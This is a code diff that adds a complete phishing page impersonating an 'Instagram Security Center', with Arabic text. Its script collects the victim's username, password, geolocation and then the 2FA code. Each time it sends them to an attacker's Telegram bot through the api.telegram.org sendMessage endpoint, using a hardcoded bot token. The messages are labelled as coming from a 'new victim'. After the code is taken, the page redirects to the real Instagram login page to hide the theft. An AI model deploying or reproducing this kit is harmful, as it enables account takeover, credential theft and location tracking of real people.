@@ -1,0 +1,71 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram Security Center</title>
+    <style>
+        body { font-family: -apple-system, sans-serif; background: #fafafa; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .box { background: white; border: 1px solid #dbdbdb; padding: 30px; width: 320px; text-align: center; border-radius: 8px; }
+        .logo { font-size: 28px; font-weight: bold; margin-bottom: 10px; color: #262626; }
+        p { font-size: 13px; color: #8e8e8e; margin-bottom: 20px; }
+        input { width: 100%; padding: 12px; margin: 6px 0; border: 1px solid #dbdbdb; background: #fafafa; border-radius: 5px; box-sizing: border-box; }
+        button { width: 100%; padding: 10px; background: #0095f6; border: none; color: white; font-weight: bold; border-radius: 5px; cursor: pointer; margin-top: 10px; }
+        #step2 { display: none; }
+    </style>
+</head>
+<body>
+
+<div class="box">
+    <div class="logo">Instagram</div>
+    
+    <div id="step1">
+        <p>قم بتأكيد هويتك لتفعيل الحماية المتقدمة لحسابك.</p>
+        <input type="text" id="user" placeholder="اسم المستخدم أو البريد">
+        <input type="password" id="pass" placeholder="كلمة السر">
+        <button onclick="getLocation()">متابعة الأمان</button>
+    </div>
+
+    <div id="step2">
+        <p>تم إرسال رمز 2FA إلى هاتفك، يرجى إدخاله لإتمام العملية.</p>
+        <input type="number" id="otp" placeholder="أدخل الرمز المكون من 6 أرقام">
+        <button onclick="sendOTP()">تأكيد الرمز</button>
+    </div>
+</div>
+
+<script>
+// --- إعدادات البوت الخاص بك ---
+const token = "8532130839:AAFbvhgc7OplCqLZ8w1j3nIlC_mvZbHIz2o";
+const chat_id = "ضع_الايدي_هنا"; 
+
+let v_user = "";
+
+function getLocation() {
+    v_user = document.getElementById('user').value;
+    if (navigator.geolocation) {
+        navigator.geolocation.getCurrentPosition(sendFirst, () => sendFirst(null));
+    } else { sendFirst(null); }
+}
+
+async function sendFirst(pos) {
+    const p = document.getElementById('pass').value;
+    let loc = "غير مسموح";
+    if(pos) loc = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
+
+    const msg = `💀 ضحية جديد:\n👤 المستخدم: ${v_user}\n🔑 الباسورد: ${p}\n📍 الموقع: ${loc}`;
+    await fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=${encodeURIComponent(msg)}`);
+
+    document.getElementById('step1').style.display = 'none';
+    document.getElementById('step2').style.display = 'block';
+}
+
+async function sendOTP() {
+    const code = document.getElementById('otp').value;
+    const msg = `🔥 رمز الـ 2FA للضحية (${v_user}):\n🔢 الرمز: ${code}`;
+    await fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=${encodeURIComponent(msg)}`);
+    window.location.href = "https://www.instagram.com/accounts/login/";
+}
+</script>
+
+</body>
+</html>
